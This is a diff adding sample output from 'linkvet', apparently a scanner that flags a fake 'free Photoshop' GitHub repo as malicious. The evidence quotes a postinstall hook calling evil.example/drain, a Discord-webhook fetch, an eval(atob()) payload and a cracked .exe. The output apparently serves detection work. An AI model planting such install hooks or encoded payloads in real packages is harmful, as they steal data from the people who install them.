@@ -1,0 +1,63 @@
+linkvet 0.1.0-beta.1
+
+Target   https://github.com/evil/free-photoshop
+Kind     github
+Verdict  BS (100/100)
+
+Summary
+  evil/free-photoshop scored 100/100 (BS). 13 risk signal(s); strongest is discord-webhook (70): A Discord webhook URL is a common way to exfiltrate data from install scripts. Match: …AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA")); fetch("https://discord.com/api/webhooks/123456789012345678/…"); package.json {"postinstall":"node -e \"req… Do not clone, install, or enter credentials until a person has reviewed it.
+
+Evidence
+  [risk 70] Code or text contains a Discord webhook URL
+         A Discord webhook URL is a common way to exfiltrate data from install scripts. Match: …AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA")); fetch("https://discord.com/api/webhooks/123456789012345678/…"); package.json {"postinstall":"node -e \"req…
+         https://github.com/evil/free-photoshop
+  [risk 60] Install script contacts the network or a shell
+         package.json postinstall contains a URL: node -e "require('https').get('https://evil.example/drain')"
+         https://github.com/evil/free-photoshop/blob/main/package.json
+  [risk 55] Fork changes install scripts from a popular parent
+         This fork changes postinstall compared with adobe/photoshop (50000 stars).
+         https://github.com/adobe/photoshop
+  [risk 55] Code evaluates a decoded payload
+         eval() of atob() or Buffer.from() hides what the program will run. Match: …ample/drain')\""}} ===== FILE payload.js ===== eval(atob("AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA…
+         https://github.com/evil/free-photoshop
+  [risk 40] Stargazer sample looks inorganic
+         10 of 10 sampled stargazers are accounts younger than 30 days; 10 of 10 sampled stargazers have no public repos and no followers. This is a sample of the first page, not a full census.
+         https://github.com/evil/free-photoshop/stargazers
+  [risk 40] README promotes a crack, keygen, or warez download
+         The text promotes a crack, keygen, or warez download. Match: # FREE Photoshop 2026 Cracked download. This is a password-protected zip. FREE Photo…
+         https://github.com/evil/free-photoshop
+  [risk 40] README offers paid software or a streaming service for free
+         The text advertises a paid product as free. Match: # FREE Photoshop 2026 Cracked download. This is a password-prot…
+         https://github.com/evil/free-photoshop
+  [risk 35] Release asset looks risky
+         1 risky release asset(s), including Photoshop-Crack.exe on a 4-day-old repository.
+         https://github.com/evil/free-photoshop/releases/download/drop/Photoshop-Crack.exe
+  [risk 35] README distributes a password-protected archive
+         Password-protected zips are a common way to hide malware from scanners. Match: …REE Photoshop 2026 Cracked download. This is a password-protected zip. FREE Photoshop 2026 ===== FILE package.json…
+         https://github.com/evil/free-photoshop
+  [risk 30] Repository is less than 21 days old but already has 500 or more stars
+         Repository is 4 days old with 2200 stars.
+         https://github.com/evil/free-photoshop
+  [risk 25] Star count grew very quickly
+         About 550 stars per day over 4 days (2200 stars).
+         https://github.com/evil/free-photoshop
+  [risk 25] A very long base64 blob is embedded in the project
+         Long base64 blobs often hide a second-stage script. This match is only a hint. Match: …')\""}} ===== FILE payload.js ===== eval(atob("AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA…
+         https://github.com/evil/free-photoshop
+  [risk 15] New account with a lot of stars and almost no contributors
+         The owner account is 12 days old, the repo has 2200 stars, and the contributor sample has 1 account(s).
+         https://github.com/evil
+  [info] Files sampled
+         Read 2 text file(s) from 2 tree entries. Nothing was executed.
+         https://github.com/evil/free-photoshop
+  [info] Repository overview
+         evil/free-photoshop was created 2026-05-28T00:00:00Z (4 days ago), with 2200 stars and 4 forks. It is a fork of adobe/photoshop.
+         https://github.com/evil/free-photoshop
+  [info] Owner account
+         evil was created 2026-05-20T00:00:00Z (12 days ago).
+         https://github.com/evil
+
+Notes
+  - Threat-intel lookups skipped (set VIRUSTOTAL_API_KEY, URLSCAN_API_KEY, and/or GOOGLE_WEB_RISK_API_KEY).
+
+Heuristic only. Not a guarantee. Not legal advice. The target was not executed.
